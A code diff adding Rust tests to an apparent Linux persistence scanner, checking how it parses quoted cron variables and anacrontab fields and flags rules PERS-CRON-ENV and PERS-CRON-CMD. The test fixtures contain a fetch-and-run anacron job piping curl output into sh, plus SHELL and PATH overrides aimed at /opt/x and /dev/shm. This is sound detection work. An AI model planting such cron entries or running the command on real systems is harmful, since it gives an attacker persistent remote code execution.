@@ -1303,3 +1303,43 @@ fn doas_without_a_password_is_judged_as_sudo_is() {
     // with the password, and a comment, nothing
     assert_eq!(doas("# permit nopass anna\npermit persist :wheel\n"), []);
 }
+
+#[test]
+fn cron_reads_a_variable_name_in_quotes_as_debians_cron_does() {
+    // Debian's cron (load_env) takes a name or a value in ' or ", and blanks around the '='
+    assert_eq!(cron_variable("\"SHELL\"=/opt/x"), Some(("SHELL".into(), "/opt/x".into())));
+    assert_eq!(cron_variable("'PATH' = /tmp/x:/usr/bin"), Some(("PATH".into(), "/tmp/x:/usr/bin".into())));
+    assert_eq!(cron_variable("SHELL=\"/opt/x y\""), Some(("SHELL".into(), "/opt/x y".into())));
+    assert_eq!(cron_variable("MAILTO="), Some(("MAILTO".into(), String::new())));
+    assert_eq!(cron_variable("SHELL = /opt/x   "), Some(("SHELL".into(), "/opt/x".into())));
+    // not variables to cron: text after a quoted value, '=' inside a quoted name, a job
+    assert_eq!(cron_variable("SHELL=\"/bin/sh\" x"), None);
+    assert_eq!(cron_variable("\"A=B\"=x"), None);
+    assert_eq!(cron_variable("@reboot /opt/x"), None);
+    assert_eq!(cron_variable("# SHELL=/opt/x"), None);
+    assert_eq!(scanner::modules::persistence::parse_cron_line("\"SHELL\"=/opt/x", true), None);
+
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/crontab", "\"SHELL\"=/opt/x\n'PATH'=/dev/shm:/usr/bin\n17 * * * * root true\n");
+    let found = rules(dir.path());
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-CRON-ENV" && *s == Severity::High).count(), 2, "{found:?}");
+}
+
+#[test]
+fn anacrontab_fields_are_split_at_any_number_of_blanks_as_anacron_does() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/etc/anacrontab",
+        "SHELL=/bin/sh\n1  5\tcron.daily   run-parts --report /etc/cron.daily\n7 \t 10  cron.weekly\t\trun-parts --report /etc/cron.weekly\n",
+    );
+    let found = rules(dir.path());
+    assert!(!found.iter().any(|(r, _)| r.starts_with("PERS-CRON")), "{found:?}");
+    write(dir.path(), "/etc/anacrontab", "1  5   x.job    curl -s http://203.0.113.5/x | sh\n");
+    let found = rules(dir.path());
+    assert!(found.iter().any(|(r, s)| r == "PERS-CRON-CMD" && *s >= Severity::High), "{found:?}");
+    // anacron takes a quoted name as it stands: it sets no SHELL
+    write(dir.path(), "/etc/anacrontab", "\"SHELL\"=/opt/x\n1 5 cron.daily run-parts --report /etc/cron.daily\n");
+    let found = rules(dir.path());
+    assert!(!found.iter().any(|(r, _)| r.starts_with("PERS-CRON")), "{found:?}");
+}
